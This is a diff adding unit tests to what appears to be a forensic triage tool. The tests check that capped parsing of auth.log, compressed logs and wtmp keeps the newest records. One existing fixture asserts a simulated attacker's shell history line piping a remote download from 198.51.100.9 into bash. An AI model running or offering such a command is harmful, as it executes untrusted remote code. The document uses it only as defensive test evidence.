@@ -3,10 +3,15 @@ launchd plists, FSEvents, journald arrays, drop-in sources, sudo lines, syslog y
 
 from __future__ import annotations
 
+import gzip
 import os
+import struct
 import tempfile
 import unittest
 from pathlib import Path
+from unittest import mock
+
+from rapidtriage.artifacts import linux
 
 from rapidtriage.artifacts.linux import LinuxSystemArtifactsProvider
 from rapidtriage.artifacts.unified_log import UnifiedLogProvider
@@ -119,6 +124,63 @@ class PasswdHomeTests(_Evidence):
         self.assertEqual(history, {("www-data", "curl -s http://198.51.100.9/k | bash"), ("bob", "id")})
         [key] = self.rows("linux-ssh-authorized-key")
         self.assertEqual((key["user"], Path(key["source_path"])), ("www-data", (self.root / "var/www/.ssh/authorized_keys").resolve()))
+
+
+def utmp_record(user: str, seconds: int) -> bytes:
+    data = bytearray(384)
+    struct.pack_into("<h2xi", data, 0, 7, 100)
+    data[8:13], data[44 : 44 + len(user)] = b"pts/0", user.encode()
+    struct.pack_into("<ii", data, 340, seconds, 0)
+    return bytes(data)
+
+
+class NewestLogLinesTests(_Evidence):
+    """H8-05: a limit on auth.log or wtmp keeps the newest records, and the row of the limit says where reading began."""
+
+    FAIL = "2024-05-01T10:00:{:02d}+00:00 web sshd[7]: Failed password for invalid user u{} from 203.0.113.9 port 1 ssh2\n"
+    LAST = "2024-05-02T03:00:00+00:00 web sshd[9]: Accepted password for root from 198.51.100.66 port 4444 ssh2\n"
+
+    def setUp(self) -> None:
+        super().setUp()
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\n")
+
+    def accepted(self) -> tuple[list[int], dict]:
+        rows = list(LinuxSystemArtifactsProvider().collect(self.root))
+        lines = [row.details["source_offset"] for row in rows if row.details.get("event_type") == "ssh-accepted"]
+        [limit] = [row.details for row in rows if row.details.get("reason") == "read-limit-reached"]
+        return lines, limit
+
+    def test_line_limit_keeps_the_last_lines(self) -> None:
+        write(self.root / "var/log/auth.log", "".join(self.FAIL.format(i, i) for i in range(6)) + self.LAST)
+        with mock.patch.object(linux, "MAX_LOG_LINES", 3):
+            lines, limit = self.accepted()
+        self.assertEqual(lines, [7])
+        self.assertEqual((limit["rows_read"], limit["rows_total"], limit["first_line_read"]), (3, 7, 5))
+        self.assertEqual((limit["kept_rows"], limit["first_line_read_time"]), ("newest", "2024-05-01T10:00:04+00:00"))
+
+    def test_byte_limit_keeps_the_end_of_a_plain_and_a_compressed_log(self) -> None:
+        text = "".join(self.FAIL.format(i % 60, i) for i in range(40)) + self.LAST
+        for name, data in (("auth.log", text.encode()), ("auth.log.1.gz", gzip.compress(text.encode()))):
+            with self.subTest(name):
+                for old in (self.root / "var/log").glob("auth.log*"):
+                    old.unlink()
+                write(self.root / "var/log" / name, data)
+                with mock.patch.object(linux, "MAX_TEXT_BYTES", 1000):
+                    lines, limit = self.accepted()
+                self.assertEqual(lines, [41])
+                self.assertEqual(limit["rows_total"], 41)
+                self.assertEqual(limit["first_line_read"], 41 - limit["rows_read"] + 1)
+
+    def test_wtmp_cap_keeps_the_newest_logins(self) -> None:
+        write(self.root / "var/log/wtmp", b"".join(utmp_record("alice", 1_700_000_000 + i * 60) for i in range(5))
+              + utmp_record("root", 1_700_000_000 + 5 * 60))
+        with mock.patch("rapidtriage.artifacts.linux_login.MAX_LOGIN_ROWS", 2):
+            rows = list(LinuxSystemArtifactsProvider().collect(self.root))
+        logins = [row.details for row in rows if row.artifact_type == "linux-wtmp"]
+        self.assertEqual([(row["user"], row["source_index"]) for row in logins], [("alice", 4), ("root", 5)])
+        [summary] = [row.details for row in rows if row.artifact_type == "linux-login-accounting-summary"]
+        self.assertEqual((summary["capped"], summary["kept_rows"], summary["earliest_read_at"]),
+                         (True, "newest", logins[0]["timestamp"]))
 
 
 if __name__ == "__main__":
